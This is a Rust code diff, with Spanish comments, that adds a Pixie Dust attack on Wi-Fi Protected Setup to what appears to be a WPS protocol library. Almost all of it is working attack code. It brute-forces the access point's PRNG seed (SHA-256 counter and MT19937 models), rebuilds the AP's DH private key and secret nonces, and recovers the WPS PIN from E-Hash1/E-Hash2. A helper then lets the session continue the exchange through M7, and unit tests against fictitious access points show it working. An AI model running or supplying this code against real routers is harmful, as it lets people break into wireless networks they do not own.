@@ -1159,6 +1159,42 @@ impl RegistrarSession {
         Ok(())
     }
 
+    /// Fija el PIN de la sesión (p. ej. tras recuperarlo con Pixie) y
+    /// recalcula PSK1/PSK2 si las claves ya se derivaron (M1 procesado).
+    pub fn set_pin(&mut self, pin: [u8; 8]) {
+        self.pin = pin;
+        if let Some(k) = &self.keys {
+            let (p1, p2) = derive_psk_halves(&k.authkey, &pin);
+            self.psk1 = p1;
+            self.psk2 = p2;
+        }
+    }
+
+    /// Pixie: busca la semilla del PRNG del enrollee (AP) y recupera el PIN.
+    /// Requiere M1 procesado (PKE/nonce/MAC) y M3 (E-Hash1/2). Devuelve la
+    /// semilla y el PIN si alguna semilla de `seed_start..+seed_count` casa.
+    pub fn pixie_recover_pin_from_seeds(
+        &self,
+        seed_start: u64,
+        seed_count: u64,
+        model: PixiePrng,
+    ) -> Option<PixieSeedHit> {
+        self.keys.as_ref()?;
+        pixie_recover_from_seeds(
+            &self.pub_e,
+            &self.pub_r,
+            &self.privk,
+            &self.nonce_e,
+            &self.mac_e,
+            &self.nonce_r,
+            &self.e_hash1,
+            &self.e_hash2,
+            seed_start,
+            seed_count,
+            model,
+        )
+    }
+
     /// Construye M2 (registrador) a partir de M1.
     pub fn build_m2(&self, prev_m1: &[u8]) -> Result<Vec<u8>, WpsError> {
         let keys = self.keys()?.authkey;
@@ -1409,6 +1445,132 @@ pub fn pixie_recover_pin(
                 out.copy_from_slice(pin.as_bytes());
                 return Some(out);
             }
+        }
+    }
+    None
+}
+
+// ── Pixie Dust: recuperación del PRNG del AP ───────────────────────────────
+// El chip del AP genera en un único flujo de PRNG su clave privada DH y sus
+// nonces secretos E-S1/E-S2. Con una semilla candidata se reconstruye el flujo,
+// se comprueba si la clave pública DH derivada coincide con la del AP (M1) y,
+// si coincide, se derivan las claves con nuestra privada de registrador y se
+// prueban las mitades del PIN contra E-Hash1/2 (M3/M5).
+
+/// Modelo de PRNG del AP.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum PixiePrng {
+    /// Flujo = SHA-256(seed_be8 || contador_be4) concatenado. Genérico.
+    Sha256Ctr,
+    /// Mersenne Twister MT19937 sembrado con `seed as u32` (habitual en
+    /// firmwares embebidos); palabras u32 big-endian concatenadas.
+    Mt19937,
+}
+
+struct Mt19937 {
+    mt: [u32; 624],
+    idx: usize,
+}
+
+impl Mt19937 {
+    fn new(seed: u32) -> Mt19937 {
+        let mut mt = [0u32; 624];
+        mt[0] = seed;
+        for i in 1..624 {
+            mt[i] = 1812433253u32
+                .wrapping_mul(mt[i - 1] ^ (mt[i - 1] >> 30))
+                .wrapping_add(i as u32);
+        }
+        Mt19937 { mt, idx: 624 }
+    }
+
+    fn next_u32(&mut self) -> u32 {
+        if self.idx >= 624 {
+            for i in 0..624 {
+                let y = (self.mt[i] & 0x8000_0000) | (self.mt[(i + 1) % 624] & 0x7fff_ffff);
+                self.mt[i] = self.mt[(i + 397) % 624] ^ (y >> 1) ^ if y & 1 != 0 { 0x9908_b0df } else { 0 };
+            }
+            self.idx = 0;
+        }
+        let mut y = self.mt[self.idx];
+        self.idx += 1;
+        y ^= y >> 11;
+        y ^= (y << 7) & 0x9d2c_5680;
+        y ^= (y << 15) & 0xefc6_0000;
+        y ^= y >> 18;
+        y
+    }
+}
+
+/// Flujo de 64 bytes: 32 para la clave privada DH, 16 E-S1 y 16 E-S2.
+fn pixie_prng_stream(model: PixiePrng, seed: u64) -> [u8; 64] {
+    let mut out = [0u8; 64];
+    match model {
+        PixiePrng::Sha256Ctr => {
+            use sha2::{Digest, Sha256};
+            for (i, chunk) in out.chunks_mut(32).enumerate() {
+                let mut h = Sha256::new();
+                h.update(seed.to_be_bytes());
+                h.update((i as u32).to_be_bytes());
+                chunk.copy_from_slice(&h.finalize());
+            }
+        }
+        PixiePrng::Mt19937 => {
+            let mut rng = Mt19937::new(seed as u32);
+            for chunk in out.chunks_mut(4) {
+                chunk.copy_from_slice(&rng.next_u32().to_be_bytes());
+            }
+        }
+    }
+    out
+}
+
+/// Orden del subgrupo generado por g=2 (p es primo seguro): q = (p-1)/2.
+fn dh_order() -> BigUint {
+    (dh_prime() - 1u32.to_biguint().unwrap()) >> 1
+}
+
+/// Semilla de PRNG identificada y PIN recuperado.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct PixieSeedHit {
+    pub seed: u64,
+    pub pin: [u8; 8],
+}
+
+/// Busca la semilla del PRNG del AP en `seed_start..seed_start+seed_count`.
+/// Para cada semilla reconstruye el flujo (clave privada DH, E-S1, E-S2),
+/// compara `g^priv mod p` con `pke` (M1 del AP) y, si coincide, deriva las
+/// claves con nuestra privada de registrador y prueba las mitades del PIN
+/// contra `e_hash1`/`e_hash2`. `None` si ninguna semilla casa.
+#[allow(clippy::too_many_arguments)]
+pub fn pixie_recover_from_seeds(
+    pke: &[u8; 192],
+    pkr: &[u8; 192],
+    priv_r: &BigUint,
+    nonce_e: &[u8; 16],
+    mac_e: &[u8; 6],
+    nonce_r: &[u8; 16],
+    e_hash1: &[u8; 32],
+    e_hash2: &[u8; 32],
+    seed_start: u64,
+    seed_count: u64,
+    model: PixiePrng,
+) -> Option<PixieSeedHit> {
+    let q = dh_order();
+    for seed in seed_start..seed_start.saturating_add(seed_count) {
+        let stream = pixie_prng_stream(model, seed);
+        let priv_e = BigUint::from_bytes_be(&stream[..32]) % &q;
+        if dh_pubkey(&priv_e) != *pke {
+            continue;
+        }
+        let shared = dh_shared(pke, priv_r);
+        let keys = derive_keys_from_shared(&shared, nonce_e, mac_e, nonce_r);
+        let mut es1 = [0u8; 16];
+        let mut es2 = [0u8; 16];
+        es1.copy_from_slice(&stream[32..48]);
+        es2.copy_from_slice(&stream[48..64]);
+        if let Some(pin) = pixie_recover_pin(&keys.authkey, pke, pkr, e_hash1, e_hash2, &es1, &es2) {
+            return Some(PixieSeedHit { seed, pin });
         }
     }
     None
@@ -2088,6 +2250,135 @@ mod tests {
         let (session, reg, mut e1, e2, authkey, es1, es2) = pixie_fixture(*b"12345670");
         e1[0] ^= 1;
         assert!(pixie_recover_pin(&authkey, &session.pub_e, &reg.pub_r, &e1, &e2, &es1, &es2).is_none());
+    }
+
+    #[test]
+    fn pixie_seed_search_recovers_pin_from_weak_prng() {
+        // AP ficticio cuyo PRNG (modelo documentado) genera su privada DH y
+        // E-S1/E-S2 de un mismo flujo con semilla conocida.
+        let seed = 0x1234u64;
+        let model = PixiePrng::Sha256Ctr;
+        let stream = pixie_prng_stream(model, seed);
+        let q = dh_order();
+        let priv_e = BigUint::from_bytes_be(&stream[..32]) % &q;
+        let pke = dh_pubkey(&priv_e);
+        let es1: [u8; 16] = stream[32..48].try_into().unwrap();
+        let es2: [u8; 16] = stream[48..64].try_into().unwrap();
+        // Registrador (nosotros) con su privada conocida.
+        let priv_r = BigUint::from(0x0BADF00Du32);
+        let pkr = dh_pubkey(&priv_r);
+        let nonce_e = [0x11u8; 16];
+        let nonce_r = [0x22u8; 16];
+        let mac_e = [0x02, 0x11, 0x22, 0x33, 0x44, 0x55];
+        let shared = dh_shared(&pke, &priv_r);
+        let keys = derive_keys_from_shared(&shared, &nonce_e, &mac_e, &nonce_r);
+        let pin = *b"12345670";
+        let (psk1, psk2) = derive_psk_halves(&keys.authkey, &pin);
+        let e_hash1 = hmac_sha256(&keys.authkey, &[&es1, &psk1, &pke, &pkr]);
+        let e_hash2 = hmac_sha256(&keys.authkey, &[&es2, &psk2, &pke, &pkr]);
+
+        let hit = pixie_recover_from_seeds(
+            &pke, &pkr, &priv_r, &nonce_e, &mac_e, &nonce_r, &e_hash1, &e_hash2,
+            seed - 3, 7, model,
+        )
+        .expect("la semilla está en el rango");
+        assert_eq!(hit.seed, seed);
+        assert_eq!(hit.pin, pin);
+
+        // Fuera de rango -> nada.
+        assert!(pixie_recover_from_seeds(
+            &pke, &pkr, &priv_r, &nonce_e, &mac_e, &nonce_r, &e_hash1, &e_hash2,
+            seed + 100, 5, model,
+        )
+        .is_none());
+        // Otro modelo -> nada (no coincide el flujo).
+        assert!(pixie_recover_from_seeds(
+            &pke, &pkr, &priv_r, &nonce_e, &mac_e, &nonce_r, &e_hash1, &e_hash2,
+            seed - 3, 7, PixiePrng::Mt19937,
+        )
+        .is_none());
+    }
+
+    #[test]
+    fn pixie_seed_search_mt19937_model() {
+        let seed = 7u64;
+        let model = PixiePrng::Mt19937;
+        let stream = pixie_prng_stream(model, seed);
+        let q = dh_order();
+        let priv_e = BigUint::from_bytes_be(&stream[..32]) % &q;
+        let pke = dh_pubkey(&priv_e);
+        let es1: [u8; 16] = stream[32..48].try_into().unwrap();
+        let es2: [u8; 16] = stream[48..64].try_into().unwrap();
+        let priv_r = BigUint::from(424243u32);
+        let pkr = dh_pubkey(&priv_r);
+        let nonce_e = [0x11u8; 16];
+        let nonce_r = [0x22u8; 16];
+        let mac_e = [0x02, 0x11, 0x22, 0x33, 0x44, 0x55];
+        let shared = dh_shared(&pke, &priv_r);
+        let keys = derive_keys_from_shared(&shared, &nonce_e, &mac_e, &nonce_r);
+        let pin = *b"00005678";
+        let (psk1, psk2) = derive_psk_halves(&keys.authkey, &pin);
+        let e_hash1 = hmac_sha256(&keys.authkey, &[&es1, &psk1, &pke, &pkr]);
+        let e_hash2 = hmac_sha256(&keys.authkey, &[&es2, &psk2, &pke, &pkr]);
+
+        let hit = pixie_recover_from_seeds(
+            &pke, &pkr, &priv_r, &nonce_e, &mac_e, &nonce_r, &e_hash1, &e_hash2,
+            0, 20, model,
+        )
+        .expect("MT19937 con semilla 7 en el rango");
+        assert_eq!(hit.seed, seed);
+        assert_eq!(hit.pin, pin);
+    }
+
+    #[test]
+    fn registrar_seed_search_recovers_unknown_pin() {
+        // Pixie completo en la sesión registrador: el AP (enrollee) usa un PRNG
+        // débil; con M1+M3 se recupera la semilla, el PIN y se sigue M4-M7.
+        let model = PixiePrng::Sha256Ctr;
+        let seed = 0x00C0FFEEu64;
+        let stream = pixie_prng_stream(model, seed);
+        let q = dh_order();
+        let priv_e = BigUint::from_bytes_be(&stream[..32]) % &q;
+        let es1: [u8; 16] = stream[32..48].try_into().unwrap();
+        let es2: [u8; 16] = stream[48..64].try_into().unwrap();
+        let pin = *b"12345670";
+        let mut e = EnrolleeSession::new(
+            [0x02, 0x11, 0x22, 0x33, 0x44, 0x55],
+            [0xAA; 16],
+            [0x11; 16],
+            priv_e,
+        );
+        // Registrador en modo Pixie: PIN desconocido (placeholder).
+        let mut r = RegistrarSession::new(
+            [0xD8, 0xA7, 0x56, 0x31, 0xBF, 0x13],
+            [0xBB; 16],
+            [0x22; 16],
+            BigUint::from(987654u32),
+            b"00000000",
+        );
+        let m1 = e.build_m1();
+        r.process_m1(&m1).expect("M1 registrador");
+        let m2 = r.build_m2(&m1).expect("M2 registrador");
+        e.process_m2(&m2, &m1, &pin).expect("M2 enrollee");
+        let m3 = e.build_m3(&m2, es1, es2).expect("M3 enrollee");
+        r.process_m3(&m3, &m2).expect("M3 registrador");
+
+        let hit = r
+            .pixie_recover_pin_from_seeds(seed - 2, 5, model)
+            .expect("la semilla está en el rango");
+        assert_eq!(hit.seed, seed);
+        assert_eq!(hit.pin, pin);
+        r.set_pin(hit.pin);
+
+        // Con el PIN recuperado el intercambio continúa hasta M7.
+        let m4 = r.build_m4(&m3, [0x33; 16], [0x44; 16], &[0x55; 16]).expect("M4");
+        e.process_m4(&m4, &m3).expect("M4 enrollee");
+        let m5 = e.build_m5(&m4, &[0x88; 16]).expect("M5 enrollee");
+        r.process_m5(&m5, &m4).expect("M5 registrador");
+        let m6 = r.build_m6(&m5, [0x44; 16], &[0x66; 16]).expect("M6");
+        e.process_m6(&m6, &m5).expect("M6 enrollee");
+        let m7 = e.build_m7(&m6, &[0x99; 16]).expect("M7 enrollee");
+        r.process_m7(&m7, &m6).expect("M7 registrador");
     }
 
     fn pixie_fixture(
